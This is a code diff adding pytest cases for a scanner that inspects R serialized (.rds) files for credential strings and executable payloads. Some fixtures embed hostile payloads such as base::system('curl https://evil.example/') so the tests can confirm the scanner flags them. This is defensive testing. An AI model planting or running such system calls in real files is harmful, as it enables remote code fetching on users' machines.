@@ -765,6 +765,51 @@ def test_scan_allows_benign_json_credential_key_metadata(tmp_path: Path) -> None
     _assert_r_credential_control(path, '{"token": "standard", "client.secret": "metadata"}')
 
 
+def test_r_credential_assignment_after_grouped_prefix_with_trailing_statement() -> None:
+    text = '(x)["secret"=r"(abcdef)"] # note\nbody'
+    assert r_scanner_module._contains_r_credential_assignment(text)
+
+
+def test_grouped_call_at_start_preserves_later_findings(tmp_path: Path) -> None:
+    path = tmp_path / "grouped.rds"
+    _assert_r_credential_control(path, '(list)(token="standard"); x')
+
+    _write_raw_r_serialized(path, '(list)(token="standard"); base::system("curl"); x')
+    result = RSerializedScanner().scan(str(path))
+    assert _single_check_status(result, "Executable Symbol Context Analysis") == CheckStatus.FAILED
+    assert _single_check_status(result, "Serialized Expression Payload Detection") == CheckStatus.FAILED
+    assert _single_check_status(result, "Credential-like String Detection") == CheckStatus.PASSED
+
+
+@pytest.mark.parametrize("prefix", ["(list)", "list"])
+def test_chained_calls_visit_each_receiver_a_bounded_number_of_times(tmp_path: Path, prefix: str) -> None:
+    path = tmp_path / "chain.rds"
+    depth = 9
+    expression = prefix + "()" * depth + '(token="standard")'
+    with patch.object(
+        r_scanner_module,
+        "_r_open_paren_starts_argument_list",
+        wraps=r_scanner_module._r_open_paren_starts_argument_list,
+    ) as calls:
+        _assert_r_credential_control(path, expression + "; x")
+    assert calls.call_count <= 4 * (depth + 2)
+
+    _write_raw_r_serialized(path, expression + '; base::system("curl"); x')
+    result = RSerializedScanner().scan(str(path))
+    assert _single_check_status(result, "Executable Symbol Context Analysis") == CheckStatus.FAILED
+    assert _single_check_status(result, "Credential-like String Detection") == CheckStatus.PASSED
+
+
+def test_grouped_call_with_comment_before_continuation(tmp_path: Path) -> None:
+    path = tmp_path / "grouped-continuation.rds"
+    _assert_r_credential_control(path, '(x)(# note\n token="standard")')
+    _write_raw_r_serialized(path, "(x)(# note\nbase::system('curl https://evil.example/'))")
+    result = RSerializedScanner().scan(str(path))
+    assert "r_serialized_continuation_parse_incomplete" not in result.metadata.get("scan_outcome_reasons", [])
+    assert _single_check_status(result, "Executable Symbol Context Analysis") == CheckStatus.FAILED
+    assert _single_check_status(result, "Serialized Expression Payload Detection") == CheckStatus.FAILED
+
+
 def test_r_named_argument_helper_stops_function_body_at_completed_statement() -> None:
     text = 'function(token = "standard") "body"\nvalue'
     equals_position = text.index("=")
@@ -1279,12 +1324,29 @@ def test_scan_repeated_subscripts_share_span_and_statement_indexes(tmp_path: Pat
     with (
         patch.object(r_scanner_module, "_r_non_code_spans", wraps=r_scanner_module._r_non_code_spans) as spans,
         patch.object(r_scanner_module, "_r_statement_starts", wraps=r_scanner_module._r_statement_starts) as statements,
+        patch.object(
+            r_scanner_module, "_iter_r_raw_string_spans", wraps=r_scanner_module._iter_r_raw_string_spans
+        ) as raw_literals,
     ):
         _assert_r_credential_control(tmp_path / "subscripts.rds", metadata)
+
+    # Raw assignments and unterminated strings may each walk the fragment, never once per subscript.
+    assert sum(call.args[0] == metadata for call in raw_literals.call_args_list) <= 2
 
     # The serialization header can be examined as a short continuation prefix.
     for analysis in (spans, statements):
         assert sum(call.args[0] == metadata for call in analysis.call_args_list) == 1
+
+
+def test_unresolved_continuation_preserves_execution_evidence(tmp_path: Path) -> None:
+    path = tmp_path / "continuation.rds"
+    prefix = "x$" * 1500 + "f("
+    _write_raw_r_serialized(path, f"{prefix}\nbase::system('curl https://evil.example/')")
+    result = RSerializedScanner().scan(str(path))
+    assert not result.success
+    assert "r_serialized_continuation_parse_incomplete" in result.metadata["scan_outcome_reasons"]
+    assert _single_check_status(result, "Executable Symbol Context Analysis") == CheckStatus.FAILED
+    assert _single_check_status(result, "Serialized Expression Payload Detection") == CheckStatus.FAILED
 
 
 def test_scan_deep_repeat_prefix_is_bounded_without_recursion_error(tmp_path: Path) -> None:
